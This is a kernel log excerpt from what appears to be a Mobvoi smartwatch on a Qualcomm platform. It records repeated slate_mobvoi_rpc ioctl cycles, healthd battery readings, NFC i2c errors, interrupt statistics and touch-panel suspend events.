+[-] PS| <12>[   46.556718][  T909] healthd: battery l=100 v=4414 t=34.6 h=2 st=2 c=61945 fc=640000 cc=3 chg=u
+[-] PS| <4>[   46.763300][ T2061] slate_mobvoi_rpc_char_open
+[-] PS| <6>[   46.763330][ T2061] slate_mobvoi_rpc:slate_mobvoi_rpc_ioctl cmd=0x80551001,arg=3776599300
+[-] PS| <6>[   46.763337][ T2061] slate_mobvoi_rpc:p_rpc_data: opcode=78,payload_size=4
+[-] PS| <6>[   46.763345][ T2061] slate_mobvoi_rpc:rpc tx msg,wakeup hold
+[-] PS| <6>[   46.765331][ T2061] slate_mobvoi_rpc:rpc tx msg,wakeup release
+[-] PS| <6>[   46.765350][ T2061] slate_mobvoi_rpc:slate_mobvoi_rpc_ioctl rs=0
+[-] PS| <4>[   46.765403][ T2061] slate_mobvoi_rpc_char_close
+[-] PS| <4>[   47.067536][ T2061] slate_mobvoi_rpc_char_open
+[-] PS| <6>[   47.067568][ T2061] slate_mobvoi_rpc:slate_mobvoi_rpc_ioctl cmd=0x80551001,arg=3776599300
+[-] PS| <6>[   47.067577][ T2061] slate_mobvoi_rpc:p_rpc_data: opcode=57,payload_size=1
+[-] PS| <6>[   47.067585][ T2061] slate_mobvoi_rpc:rpc tx msg,wakeup hold
+[-] PS| <6>[   47.073410][ T2061] slate_mobvoi_rpc:rpc tx msg,wakeup release
+[-] PS| <6>[   47.073433][ T2061] slate_mobvoi_rpc:slate_mobvoi_rpc_ioctl rs=0
+[-] PS| <4>[   47.073574][ T2061] slate_mobvoi_rpc_char_close
+[-] PS| <4>[   47.377370][ T2061] slate_mobvoi_rpc_char_open
+[-] PS| <6>[   47.377398][ T2061] slate_mobvoi_rpc:slate_mobvoi_rpc_ioctl cmd=0x80551001,arg=3776599300
+[-] PS| <6>[   47.377406][ T2061] slate_mobvoi_rpc:p_rpc_data: opcode=80,payload_size=1
+[-] PS| <6>[   47.377414][ T2061] slate_mobvoi_rpc:rpc tx msg,wakeup hold
+[-] PS| <6>[   47.389610][ T2061] slate_mobvoi_rpc:rpc tx msg,wakeup release
+[-] PS| <6>[   47.389629][ T2061] slate_mobvoi_rpc:slate_mobvoi_rpc_ioctl rs=0
+[-] PS| <4>[   47.389715][ T2061] slate_mobvoi_rpc_char_close
+[-] PS| <4>[   47.691462][ T2061] slate_mobvoi_rpc_char_open
+[-] PS| <6>[   47.691515][ T2061] slate_mobvoi_rpc:slate_mobvoi_rpc_ioctl cmd=0x80551001,arg=3776599300
+[-] PS| <6>[   47.691523][ T2061] slate_mobvoi_rpc:p_rpc_data: opcode=79,payload_size=4
+[-] PS| <6>[   47.691532][ T2061] slate_mobvoi_rpc:rpc tx msg,wakeup hold
+[-] PS| <6>[   47.701384][ T2061] slate_mobvoi_rpc:rpc tx msg,wakeup release
+[-] PS| <6>[   47.701416][ T2061] slate_mobvoi_rpc:slate_mobvoi_rpc_ioctl rs=0
+[-] PS| <4>[   47.701672][ T2061] slate_mobvoi_rpc_char_close
+[-] PS| <6>[   47.719054][ T2883] bt541_ts_device 1-0020: enable_wakeup=1
+[-] PS| <4>[   48.009908][ T2061] slate_mobvoi_rpc_char_open
+[-] PS| <6>[   48.009949][ T2061] slate_mobvoi_rpc:slate_mobvoi_rpc_ioctl cmd=0x80551001,arg=3776599300
+[-] PS| <6>[   48.009957][ T2061] slate_mobvoi_rpc:p_rpc_data: opcode=69,payload_size=1
+[-] PS| <6>[   48.009965][ T2061] slate_mobvoi_rpc:rpc tx msg,wakeup hold
+[-] PS| <6>[   48.016924][ T2061] slate_mobvoi_rpc:rpc tx msg,wakeup release
+[-] PS| <6>[   48.016950][ T2061] slate_mobvoi_rpc:slate_mobvoi_rpc_ioctl rs=0
+[-] PS| <4>[   48.017048][ T2061] slate_mobvoi_rpc_char_close
+[-] PS| <3>[   48.167866][  T910] st21nfc_dev_read: i2c_master_recv returned -107
+[-] PS| <6>[   48.167913][  T910]  ### ST21NFC_SET_POLARITY_HIGH ###
+[-] PS| <6>[   48.168058][  T910] st21nfc_dev_ioctl Double Pulse Request
+[-] PS| <6>[   48.221222][  T910] st21nfc_dev_ioctl done Double Pulse Request
+[-] PS| <6>[   48.270636][  T930] slatecom_dev:send_time_data cmd success
+[-] PS| <6>[   48.274838][  T930] slatecom_dev:send_time_data cmd success
+[-] PS| <4>[   48.318493][ T2061] slate_mobvoi_rpc_char_open
+[-] PS| <6>[   48.318694][ T2061] slate_mobvoi_rpc:slate_mobvoi_rpc_ioctl cmd=0x80551001,arg=3776599300
+[-] PS| <6>[   48.318844][ T2061] slate_mobvoi_rpc:p_rpc_data: opcode=75,payload_size=1
+[-] PS| <6>[   48.318856][ T2061] slate_mobvoi_rpc:rpc tx msg,wakeup hold
+[-] PS| <6>[   48.325738][ T2061] slate_mobvoi_rpc:rpc tx msg,wakeup release
+[-] PS| <6>[   48.326019][ T2061] slate_mobvoi_rpc:slate_mobvoi_rpc_ioctl rs=0
+[-] PS| <4>[   48.326127][ T2061] slate_mobvoi_rpc_char_close
+[-] PS| <6>[   48.354693][  T262] (virq:irq_count)- GICv3:IPI(1):63472 GICv3:arch_timer(11):50493 GICv3:mmc0(25):21964 GICv3:IPI(2):7672 GICv3:glink-native-rpm-glink(24):5460 GICv3:glink-native-adsp(208):4876 GICv3:gpi_dma4a00000_gpii0(33):3804 GICv3:IPI(6):2968 GICv3:msm_drm(130):1215 GICv3:glink-native-modem(209):1112 
+[-] PS| <6>[   48.355105][  T262] (cpu:irq_count)- 0:69876 1:33110 2:31999 3:32045 
+[-] PS| <6>[   48.355128][  T262] (ipi:irq_count)- 0:63474 1:7672 2:0 3:0 4:30 5:2968 6:0 
+[-] PS| <6>[   50.287772][  T928] monaco-asoc-snd soc:spf_core_platform:sound: check_userspace_service_state: pcm_id 3 state 0
+[-] PS| <6>[   50.381343][ T1450] monaco-asoc-snd soc:spf_core_platform:sound: check_userspace_service_state: pcm_id 2 state 0
+[-] PS| <6>[   50.388201][    C0] audio_prm_callback: hit default case
+[-] PS| <12>[   50.454322][  T909] healthd: battery l=100 v=4379 t=34.8 h=2 st=2 c=61945 fc=640000 cc=3 chg=u
+[-] PS| <6>[   50.510114][    C0] audio_prm_callback: hit default case
+[-] PS| <12>[   50.520563][  T909] healthd: battery l=100 v=4405 t=34.8 h=2 st=2 c=61945 fc=640000 cc=3 chg=u
+[-] PS| <12>[   50.598646][  T909] healthd: battery l=100 v=4389 t=34.8 h=2 st=2 c=61945 fc=640000 cc=3 chg=u
+[-] PS| <12>[   50.711255][  T909] healthd: battery l=100 v=4394 t=34.8 h=2 st=2 c=61945 fc=640000 cc=3 chg=u
+[-] PS| <6>[   51.100272][ T2168] binder_alloc: 1726: pid 2168 spamming oneway? 1 buffers allocated for a total size of 434568
+[-] PS| <6>[   51.102529][ T2168] binder: 2168:2168 transaction failed 29201/-28, size 434460-0 line 3379
+[-] PS| <12>[   51.186292][  T909] healthd: battery l=100 v=4394 t=34.8 h=2 st=2 c=61945 fc=640000 cc=3 chg=u
+[-] PS| <6>[   51.303783][ T2168] binder_alloc: 1726: pid 2168 spamming oneway? 1 buffers allocated for a total size of 447552
+[-] PS| <6>[   51.304556][ T2168] binder_alloc: 1726: pid 2168 spamming oneway? 2 buffers allocated for a total size of 447792
+[-] PS| <6>[   51.304942][ T2168] binder_alloc: 1726: pid 2168 spamming oneway? 3 buffers allocated for a total size of 448064
+[-] PS| <4>[   51.822147][ T2061] slate_mobvoi_rpc_char_open
+[-] PS| <6>[   51.822187][ T2061] slate_mobvoi_rpc:slate_mobvoi_rpc_ioctl cmd=0x80551001,arg=3776599300
+[-] PS| <6>[   51.822195][ T2061] slate_mobvoi_rpc:p_rpc_data: opcode=88,payload_size=9
+[-] PS| <6>[   51.822203][ T2061] slate_mobvoi_rpc:rpc tx msg,wakeup hold
+[-] PS| <6>[   51.836760][ T2061] slate_mobvoi_rpc:rpc tx msg,wakeup release
+[-] PS| <6>[   51.836779][ T2061] slate_mobvoi_rpc:slate_mobvoi_rpc_ioctl rs=0
+[-] PS| <4>[   51.836890][ T2061] slate_mobvoi_rpc_char_close
+[-] PS| <4>[   52.137791][ T2061] slate_mobvoi_rpc_char_open
+[-] PS| <6>[   52.137827][ T2061] slate_mobvoi_rpc:slate_mobvoi_rpc_ioctl cmd=0x80551001,arg=3776599300
+[-] PS| <6>[   52.137835][ T2061] slate_mobvoi_rpc:p_rpc_data: opcode=52,payload_size=1
+[-] PS| <6>[   52.137844][ T2061] slate_mobvoi_rpc:rpc tx msg,wakeup hold
+[-] PS| <6>[   52.143764][ T2061] slate_mobvoi_rpc:rpc tx msg,wakeup release
+[-] PS| <6>[   52.143789][ T2061] slate_mobvoi_rpc:slate_mobvoi_rpc_ioctl rs=0
+[-] PS| <4>[   52.143927][ T2061] slate_mobvoi_rpc_char_close
+[-] PS| <12>[   52.207190][  T909] healthd: battery l=100 v=4397 t=34.9 h=2 st=2 c=61945 fc=640000 cc=3 chg=u
+[-] PS| <12>[   52.256467][  T909] healthd: battery l=100 v=4366 t=34.9 h=2 st=2 c=61945 fc=640000 cc=3 chg=u
+[-] PS| <12>[   52.315767][  T909] healthd: battery l=100 v=4418 t=34.7 h=2 st=2 c=61945 fc=640000 cc=3 chg=u
+[-] PS| <12>[   52.378681][  T909] healthd: battery l=100 v=4404 t=34.8 h=2 st=2 c=61945 fc=640000 cc=3 chg=u
+[-] PS| <4>[   52.446665][ T2061] slate_mobvoi_rpc_char_open
+[-] PS| <6>[   52.446701][ T2061] slate_mobvoi_rpc:slate_mobvoi_rpc_ioctl cmd=0x80551001,arg=3776599300
+[-] PS| <6>[   52.446709][ T2061] slate_mobvoi_rpc:p_rpc_data: opcode=54,payload_size=1
+[-] PS| <6>[   52.446718][ T2061] slate_mobvoi_rpc:rpc tx msg,wakeup hold
+[-] PS| <6>[   52.452054][ T2061] slate_mobvoi_rpc:rpc tx msg,wakeup release
+[-] PS| <6>[   52.452077][ T2061] slate_mobvoi_rpc:slate_mobvoi_rpc_ioctl rs=0
+[-] PS| <4>[   52.452200][ T2061] slate_mobvoi_rpc_char_close
+[-] PS| <12>[   52.486324][  T909] healthd: battery l=100 v=4400 t=34.8 h=2 st=2 c=61945 fc=640000 cc=3 chg=u
+[-] PS| <6>[   52.587883][    C0] audio_prm_callback: hit default case
+[-] PS| <6>[   52.715094][    C0] audio_prm_callback: hit default case
+[-] PS| <4>[   52.753567][ T2061] slate_mobvoi_rpc_char_open
+[-] PS| <6>[   52.753597][ T2061] slate_mobvoi_rpc:slate_mobvoi_rpc_ioctl cmd=0x80551001,arg=3776599300
+[-] PS| <6>[   52.753605][ T2061] slate_mobvoi_rpc:p_rpc_data: opcode=83,payload_size=1
+[-] PS| <6>[   52.753612][ T2061] slate_mobvoi_rpc:rpc tx msg,wakeup hold
+[-] PS| <6>[   52.807165][ T2061] slate_mobvoi_rpc:rpc tx msg,wakeup release
+[-] PS| <6>[   52.807201][ T2061] slate_mobvoi_rpc:slate_mobvoi_rpc_ioctl rs=0
+[-] PS| <4>[   52.807325][ T2061] slate_mobvoi_rpc_char_close
+[-] PS| <4>[   53.110393][ T2061] slate_mobvoi_rpc_char_open
+[-] PS| <6>[   53.110428][ T2061] slate_mobvoi_rpc:slate_mobvoi_rpc_ioctl cmd=0x80551001,arg=3776599300
+[-] PS| <6>[   53.110436][ T2061] slate_mobvoi_rpc:p_rpc_data: opcode=19,payload_size=1
+[-] PS| <6>[   53.110446][ T2061] slate_mobvoi_rpc:rpc tx msg,wakeup hold
+[-] PS| <6>[   53.113686][ T2061] slate_mobvoi_rpc:rpc tx msg,wakeup release
+[-] PS| <6>[   53.113717][ T2061] slate_mobvoi_rpc:slate_mobvoi_rpc_ioctl rs=0
+[-] PS| <4>[   53.113855][ T2061] slate_mobvoi_rpc_char_close
+[-] PS| <4>[   54.546388][ T2061] slate_mobvoi_rpc_char_open
+[-] PS| <6>[   54.546431][ T2061] slate_mobvoi_rpc:slate_mobvoi_rpc_ioctl cmd=0x80551001,arg=3776599300
+[-] PS| <6>[   54.546439][ T2061] slate_mobvoi_rpc:p_rpc_data: opcode=41,payload_size=1
+[-] PS| <6>[   54.546448][ T2061] slate_mobvoi_rpc:rpc tx msg,wakeup hold
+[-] PS| <6>[   54.547760][ T2061] slate_mobvoi_rpc:rpc tx msg,wakeup release
+[-] PS| <6>[   54.547782][ T2061] slate_mobvoi_rpc:slate_mobvoi_rpc_ioctl rs=0
+[-] PS| <4>[   54.547908][ T2061] slate_mobvoi_rpc_char_close
+[-] PS| <4>[   54.849583][ T2061] slate_mobvoi_rpc_char_open
+[-] PS| <6>[   54.849626][ T2061] slate_mobvoi_rpc:slate_mobvoi_rpc_ioctl cmd=0x80551001,arg=3776599300
+[-] PS| <6>[   54.849634][ T2061] slate_mobvoi_rpc:p_rpc_data: opcode=72,payload_size=5
+[-] PS| <6>[   54.849643][ T2061] slate_mobvoi_rpc:rpc tx msg,wakeup hold
+[-] PS| <6>[   54.857160][ T2061] slate_mobvoi_rpc:rpc tx msg,wakeup release
+[-] PS| <6>[   54.857194][ T2061] slate_mobvoi_rpc:slate_mobvoi_rpc_ioctl rs=0
+[-] PS| <4>[   54.857307][ T2061] slate_mobvoi_rpc_char_close
+[-] PS| <4>[   55.165776][ T2061] slate_mobvoi_rpc_char_open
+[-] PS| <6>[   55.165813][ T2061] slate_mobvoi_rpc:slate_mobvoi_rpc_ioctl cmd=0x80551001,arg=3776599300
+[-] PS| <6>[   55.165822][ T2061] slate_mobvoi_rpc:p_rpc_data: opcode=53,payload_size=1
+[-] PS| <6>[   55.165831][ T2061] slate_mobvoi_rpc:rpc tx msg,wakeup hold
+[-] PS| <6>[   55.170895][ T2061] slate_mobvoi_rpc:rpc tx msg,wakeup release
+[-] PS| <6>[   55.170921][ T2061] slate_mobvoi_rpc:slate_mobvoi_rpc_ioctl rs=0
+[-] PS| <4>[   55.171017][ T2061] slate_mobvoi_rpc_char_close
+[-] PS| <4>[   55.472428][ T2061] slate_mobvoi_rpc_char_open
+[-] PS| <6>[   55.472472][ T2061] slate_mobvoi_rpc:slate_mobvoi_rpc_ioctl cmd=0x80551001,arg=3776599300
+[-] PS| <6>[   55.472480][ T2061] slate_mobvoi_rpc:p_rpc_data: opcode=21,payload_size=4
+[-] PS| <6>[   55.472490][ T2061] slate_mobvoi_rpc:rpc tx msg,wakeup hold
+[-] PS| <6>[   55.480673][ T2061] slate_mobvoi_rpc:rpc tx msg,wakeup release
+[-] PS| <6>[   55.480700][ T2061] slate_mobvoi_rpc:slate_mobvoi_rpc_ioctl rs=0
+[-] PS| <4>[   55.480802][ T2061] slate_mobvoi_rpc_char_close
+[-] PS| <4>[   55.782053][ T2061] slate_mobvoi_rpc_char_open
+[-] PS| <6>[   55.782090][ T2061] slate_mobvoi_rpc:slate_mobvoi_rpc_ioctl cmd=0x80551001,arg=3776599300
+[-] PS| <6>[   55.782097][ T2061] slate_mobvoi_rpc:p_rpc_data: opcode=64,payload_size=4
+[-] PS| <6>[   55.782106][ T2061] slate_mobvoi_rpc:rpc tx msg,wakeup hold
+[-] PS| <6>[   55.783946][ T2061] slate_mobvoi_rpc:rpc tx msg,wakeup release
+[-] PS| <6>[   55.783968][ T2061] slate_mobvoi_rpc:slate_mobvoi_rpc_ioctl rs=0
+[-] PS| <4>[   55.784078][ T2061] slate_mobvoi_rpc_char_close
+[-] PS| <12>[   56.186213][  T909] healthd: battery l=100 v=4426 t=34.8 h=2 st=2 c=61945 fc=640000 cc=3 chg=u
+[-] PS| <12>[   57.224814][  T909] healthd: battery l=100 v=4438 t=35.0 h=2 st=4 c=61945 fc=640000 cc=3 chg=u
+[-] PS| <12>[   57.337234][  T909] healthd: battery l=100 v=4392 t=34.9 h=2 st=2 c=61945 fc=640000 cc=3 chg=u
+[-] PS| <12>[   57.431225][  T909] healthd: battery l=100 v=4392 t=34.9 h=2 st=2 c=61945 fc=640000 cc=3 chg=u
+[-] PS| <6>[   57.826581][  T262] (virq:irq_count)- GICv3:IPI(1):87327 GICv3:arch_timer(11):63082 GICv3:mmc0(25):33917 GICv3:IPI(2):8723 GICv3:glink-native-adsp(208):8279 GICv3:glink-native-rpm-glink(24):7661 GICv3:gpi_dma4a00000_gpii0(33):4344 GICv3:IPI(6):3858 GICv3:msm_drm(130):1687 GICv3:msm_serial_geni0(154):1244 
+[-] PS| <6>[   57.826643][  T262] (cpu:irq_count)- 0:98843 1:43148 2:41612 3:42104 
+[-] PS| <6>[   57.826657][  T262] (ipi:irq_count)- 0:87327 1:8723 2:0 3:0 4:30 5:3858 6:0 
+[-] PS| <6>[   57.988335][ T1450] monaco-asoc-snd soc:spf_core_platform:sound: check_userspace_service_state: pcm_id 3 state 0
+[-] PS| <14>[   57.989545][    T1] init: service 'adbd' requested start, but it is already running (flags: 132)
+[-] PS| <14>[   57.989625][    T1] init: Control message: Processed ctl.start for 'adbd' from pid: 1432 (system_server)
+[-] PS| <6>[   58.073571][ T1450] monaco-asoc-snd soc:spf_core_platform:sound: check_userspace_service_state: pcm_id 2 state 0
+[-] PS| <6>[   58.080323][    C0] audio_prm_callback: hit default case
+[-] PS| <6>[   58.203039][    C0] audio_prm_callback: hit default case
+[-] PS| <12>[   58.298033][  T909] healthd: battery l=100 v=4414 t=34.9 h=2 st=2 c=61945 fc=640000 cc=3 chg=u
+[-] PS| <12>[   59.327652][  T909] healthd: battery l=100 v=4424 t=34.9 h=2 st=2 c=61945 fc=640000 cc=3 chg=u
+[-] PS| <12>[   59.414164][  T909] healthd: battery l=100 v=4372 t=34.8 h=2 st=2 c=61945 fc=640000 cc=3 chg=u
+[-] PS| <12>[   59.466566][  T909] healthd: battery l=100 v=4395 t=35.0 h=2 st=2 c=61945 fc=640000 cc=3 chg=u
+[-] PS| <12>[   59.546160][  T909] healthd: battery l=100 v=4386 t=35.0 h=2 st=2 c=61945 fc=640000 cc=3 chg=u
+[-] PS| <12>[   59.593180][  T909] healthd: battery l=100 v=4371 t=35.0 h=2 st=2 c=61945 fc=640000 cc=3 chg=u
+[-] PS| <12>[   61.579378][  T909] healthd: battery l=100 v=4404 t=34.9 h=2 st=2 c=61945 fc=640000 cc=3 chg=u
+[-] PS| <12>[   62.608386][  T909] healthd: battery l=100 v=4380 t=34.9 h=2 st=2 c=61945 fc=640000 cc=3 chg=u
+[-] PS| <4>[   63.582162][ T2061] slate_mobvoi_rpc_char_open
+[-] PS| <6>[   63.582216][ T2061] slate_mobvoi_rpc:slate_mobvoi_rpc_ioctl cmd=0x80551001,arg=3776599300
+[-] PS| <6>[   63.582225][ T2061] slate_mobvoi_rpc:p_rpc_data: opcode=52,payload_size=1
+[-] PS| <6>[   63.582234][ T2061] slate_mobvoi_rpc:rpc tx msg,wakeup hold
+[-] PS| <6>[   63.583968][ T2061] slate_mobvoi_rpc:rpc tx msg,wakeup release
+[-] PS| <6>[   63.583996][ T2061] slate_mobvoi_rpc:slate_mobvoi_rpc_ioctl rs=0
+[-] PS| <4>[   63.584109][ T2061] slate_mobvoi_rpc_char_close
+[-] PS| <12>[   63.646950][  T909] healthd: battery l=100 v=4356 t=35.0 h=2 st=2 c=61945 fc=640000 cc=3 chg=u
+[-] PS| <12>[   64.684298][  T909] healthd: battery l=100 v=4400 t=35.0 h=2 st=2 c=61945 fc=640000 cc=3 chg=u
+[-] PS| <12>[   64.711440][  T909] healthd: battery l=100 v=4348 t=35.2 h=2 st=4 c=61945 fc=640000 cc=3 chg=u
+[-] PS| <12>[   64.781053][  T909] healthd: battery l=100 v=4344 t=34.9 h=2 st=2 c=61945 fc=640000 cc=3 chg=u
+[-] PS| <12>[   64.813777][  T909] healthd: battery l=100 v=4402 t=35.0 h=2 st=2 c=61945 fc=640000 cc=3 chg=u
+[-] PS| <12>[   64.840280][  T909] healthd: battery l=100 v=4400 t=35.0 h=2 st=2 c=61945 fc=640000 cc=3 chg=u
+[-] PS| <12>[   65.805641][  T909] healthd: battery l=100 v=4385 t=35.1 h=2 st=2 c=61945 fc=640000 cc=3 chg=u
+[-] PS| <12>[   66.590150][  T909] healthd: battery l=100 v=4371 t=35.2 h=2 st=4 c=-82939 fc=640000 cc=3 chg=u
+[-] PS| <12>[   66.641261][  T909] healthd: battery l=100 v=4385 t=35.1 h=2 st=2 c=-82939 fc=640000 cc=3 chg=u
+[-] PS| <12>[   66.658501][  T909] healthd: battery l=100 v=4405 t=35.1 h=2 st=2 c=-82939 fc=640000 cc=3 chg=u
+[-] PS| <6>[   67.297446][    T8] (virq:irq_count)- GICv3:IPI(1):98170 GICv3:arch_timer(11):74276 GICv3:mmc0(25):46215 GICv3:glink-native-rpm-glink(24):9617 GICv3:IPI(2):8902 GICv3:glink-native-adsp(208):8368 GICv3:gpi_dma4a00000_gpii0(33):4784 GICv3:IPI(6):4480 GICv3:msm_serial_geni0(154):1737 GICv3:msm_drm(130):1708 
+[-] PS| <6>[   67.297511][    T8] (cpu:irq_count)- 0:118901 1:49532 2:48086 3:47777 
+[-] PS| <6>[   67.297525][    T8] (ipi:irq_count)- 0:98170 1:8902 2:0 3:0 4:30 5:4480 6:0 
+[-] PS| <4>[   67.388497][ T2061] slate_mobvoi_rpc_char_open
+[-] PS| <6>[   67.388547][ T2061] slate_mobvoi_rpc:slate_mobvoi_rpc_ioctl cmd=0x80551001,arg=3776599300
+[-] PS| <6>[   67.388556][ T2061] slate_mobvoi_rpc:p_rpc_data: opcode=96,payload_size=1
+[-] PS| <6>[   67.388565][ T2061] slate_mobvoi_rpc:rpc tx msg,wakeup hold
+[-] PS| <6>[   67.390504][ T2061] slate_mobvoi_rpc:rpc tx msg,wakeup release
+[-] PS| <6>[   67.390530][ T2061] slate_mobvoi_rpc:slate_mobvoi_rpc_ioctl rs=0
+[-] PS| <4>[   67.390671][ T2061] slate_mobvoi_rpc_char_close
+[-] PS| <6>[   67.399380][ T2168] binder_alloc: 1726: pid 2168 spamming oneway? 1 buffers allocated for a total size of 447552
+[-] PS| <12>[   67.687667][  T909] healthd: battery l=100 v=4415 t=35.0 h=2 st=2 c=-82939 fc=640000 cc=3 chg=u
+[-] PS| <4>[   67.691855][ T2061] slate_mobvoi_rpc_char_open
+[-] PS| <6>[   67.691907][ T2061] slate_mobvoi_rpc:slate_mobvoi_rpc_ioctl cmd=0x80551001,arg=3776599300
+[-] PS| <6>[   67.691915][ T2061] slate_mobvoi_rpc:p_rpc_data: opcode=96,payload_size=1
+[-] PS| <6>[   67.691926][ T2061] slate_mobvoi_rpc:rpc tx msg,wakeup hold
+[-] PS| <3>[   67.697847][  T480] bt541_ts_device[zinitix_panel_notifier_cb: 4103] [touch]zinitix_panel_notifier_cb(suspend) notif_type=1,last=255 now=1
+[-] PS| <6>[   67.704380][ T2061] slate_mobvoi_rpc:rpc tx msg,wakeup release
+[-] PS| <6>[   67.704429][ T2061] slate_mobvoi_rpc:slate_mobvoi_rpc_ioctl rs=0
+[-] PS| <6>[   67.704470][  T480] slate_mobvoi_rpc:rpc tx msg,wakeup hold
+[-] PS| <4>[   67.704514][ T2061] slate_mobvoi_rpc_char_close
+[-] PS| <12>[   67.745500][  T909] healthd: battery l=100 v=4394 t=35.1 h=2 st=2 c=-82939 fc=640000 cc=3 chg=u
+[-] PS| <12>[   67.793724][  T909] healthd: battery l=100 v=4377 t=35.1 h=2 st=2 c=-82939 fc=640000 cc=3 chg=u
+[-] PS| <6>[   67.911091][  T480] slate_mobvoi_rpc:rpc tx msg,wakeup release
+[-] PS| <3>[   67.911121][  T480] bt541_ts_device 1-0020: bt541_ts_suspend start!
+[-] PS| <3>[   67.965527][  T480] bt541_ts_device 1-0020: bt541_ts_suspend end 
+[-] PS| <4>[   68.005883][ T2061] slate_mobvoi_rpc_char_open
+[-] PS| <6>[   68.005923][ T2061] slate_mobvoi_rpc:slate_mobvoi_rpc_ioctl cmd=0x80551001,arg=3776599300
+[-] PS| <6>[   68.005931][ T2061] slate_mobvoi_rpc:p_rpc_data: opcode=96,payload_size=1
+[-] PS| <6>[   68.005940][ T2061] slate_mobvoi_rpc:rpc tx msg,wakeup hold
+[-] PS| <6>[   68.027764][ T2061] slate_mobvoi_rpc:rpc tx msg,wakeup release
+[-] PS| <6>[   68.027795][ T2061] slate_mobvoi_rpc:slate_mobvoi_rpc_ioctl rs=0
+[-] PS| <4>[   68.027942][ T2061] slate_mobvoi_rpc_char_close
+[-] PS| <4>[   68.106909][  T480] [TN]slate_event_set_tn_flag:0
+[-] PS| <3>[   68.108242][  T480] bt541_ts_device[zinitix_panel_notifier_cb: 4103] [touch]zinitix_panel_notifier_cb(suspend) notif_type=1,last=1 now=1
+[-] PS| <3>[   68.108280][  T480] bt541_ts_device[zinitix_panel_notifier_cb: 4118] do not do bt541_ts_suspend
+[-] PS| <3>[   68.401384][ T2991] st21nfc_dev_write : i2c_master_send returned -107
+[-] PS| <12>[   68.716994][  T909] healthd: battery l=100 v=4407 t=35.1 h=2 st=2 c=-82939 fc=640000 cc=3 chg=u
+[-] PS| <12>[   68.758705][  T909] healthd: battery l=100 v=4342 t=35.2 h=2 st=4 c=-82939 fc=640000 cc=3 chg=u
+[-] PS| <4>[   68.765482][ T2061] slate_mobvoi_rpc_char_open
+[-] PS| <6>[   68.765536][ T2061] slate_mobvoi_rpc:slate_mobvoi_rpc_ioctl cmd=0x80551001,arg=3776599300
+[-] PS| <6>[   68.765545][ T2061] slate_mobvoi_rpc:p_rpc_data: opcode=96,payload_size=1
+[-] PS| <6>[   68.765554][ T2061] slate_mobvoi_rpc:rpc tx msg,wakeup hold
+[-] PS| <6>[   68.768024][ T2061] slate_mobvoi_rpc:rpc tx msg,wakeup release
+[-] PS| <6>[   68.768050][ T2061] slate_mobvoi_rpc:slate_mobvoi_rpc_ioctl rs=0
+[-] PS| <4>[   68.768190][ T2061] slate_mobvoi_rpc_char_close
+[-] PS| <12>[   68.919740][  T909] healthd: battery l=100 v=4415 t=35.0 h=2 st=2 c=-82939 fc=640000 cc=3 chg=u
+[-] PS| <4>[   69.229602][ T2061] slate_mobvoi_rpc_char_open
+[-] PS| <6>[   69.229646][ T2061] slate_mobvoi_rpc:slate_mobvoi_rpc_ioctl cmd=0x80551001,arg=3776599300
+[-] PS| <6>[   69.229654][ T2061] slate_mobvoi_rpc:p_rpc_data: opcode=96,payload_size=1
+[-] PS| <6>[   69.229663][ T2061] slate_mobvoi_rpc:rpc tx msg,wakeup hold
+[-] PS| <6>[   69.235959][ T2061] slate_mobvoi_rpc:rpc tx msg,wakeup release
+[-] PS| <6>[   69.235984][ T2061] slate_mobvoi_rpc:slate_mobvoi_rpc_ioctl rs=0
+[-] PS| <4>[   69.236395][ T2061] slate_mobvoi_rpc_char_close
+[-] PS| <4>[   69.537566][ T2061] slate_mobvoi_rpc_char_open
+[-] PS| <6>[   69.537612][ T2061] slate_mobvoi_rpc:slate_mobvoi_rpc_ioctl cmd=0x80551001,arg=3776599300
+[-] PS| <6>[   69.537621][ T2061] slate_mobvoi_rpc:p_rpc_data: opcode=21,payload_size=4
+[-] PS| <6>[   69.537629][ T2061] slate_mobvoi_rpc:rpc tx msg,wakeup hold
+[-] PS| <6>[   69.547942][ T2061] slate_mobvoi_rpc:rpc tx msg,wakeup release
+[-] PS| <6>[   69.547964][ T2061] slate_mobvoi_rpc:slate_mobvoi_rpc_ioctl rs=0
+[-] PS| <4>[   69.548085][ T2061] slate_mobvoi_rpc_char_close
+[-] PS| <4>[   69.849209][ T2061] slate_mobvoi_rpc_char_open
+[-] PS| <6>[   69.849260][ T2061] slate_mobvoi_rpc:slate_mobvoi_rpc_ioctl cmd=0x80551001,arg=3776599300
+[-] PS| <6>[   69.849268][ T2061] slate_mobvoi_rpc:p_rpc_data: opcode=64,payload_size=4
+[-] PS| <6>[   69.849277][ T2061] slate_mobvoi_rpc:rpc tx msg,wakeup hold
+[-] PS| <6>[   69.854562][ T2061] slate_mobvoi_rpc:rpc tx msg,wakeup release
+[-] PS| <6>[   69.854587][ T2061] slate_mobvoi_rpc:slate_mobvoi_rpc_ioctl rs=0
+[-] PS| <4>[   69.854736][ T2061] slate_mobvoi_rpc_char_close
+[-] PS| <12>[   69.938216][  T909] healthd: battery l=100 v=4428 t=35.1 h=2 st=2 c=-82939 fc=640000 cc=3 chg=u
+[-] PS| <4>[   70.157598][ T2061] slate_mobvoi_rpc_char_open
+[-] PS| <6>[   70.157632][ T2061] slate_mobvoi_rpc:slate_mobvoi_rpc_ioctl cmd=0x80551001,arg=3776599300
+[-] PS| <6>[   70.157639][ T2061] slate_mobvoi_rpc:p_rpc_data: opcode=96,payload_size=1
+[-] PS| <6>[   70.157647][ T2061] slate_mobvoi_rpc:rpc tx msg,wakeup hold
+[-] PS| <6>[   70.165490][ T2061] slate_mobvoi_rpc:rpc tx msg,wakeup release
+[-] PS| <6>[   70.165513][ T2061] slate_mobvoi_rpc:slate_mobvoi_rpc_ioctl rs=0
+[-] PS| <4>[   70.165647][ T2061] slate_mobvoi_rpc_char_close
+[-] PS| <4>[   70.489397][ T2061] slate_mobvoi_rpc_char_open
+[-] PS| <6>[   70.489436][ T2061] slate_mobvoi_rpc:slate_mobvoi_rpc_ioctl cmd=0x80551001,arg=3776599300
+[-] PS| <6>[   70.489444][ T2061] slate_mobvoi_rpc:p_rpc_data: opcode=96,payload_size=1
+[-] PS| <6>[   70.489452][ T2061] slate_mobvoi_rpc:rpc tx msg,wakeup hold
+[-] PS| <6>[   70.491381][ T2061] slate_mobvoi_rpc:rpc tx msg,wakeup release
+[-] PS| <6>[   70.491406][ T2061] slate_mobvoi_rpc:slate_mobvoi_rpc_ioctl rs=0
+[-] PS| <4>[   70.491559][ T2061] slate_mobvoi_rpc_char_close
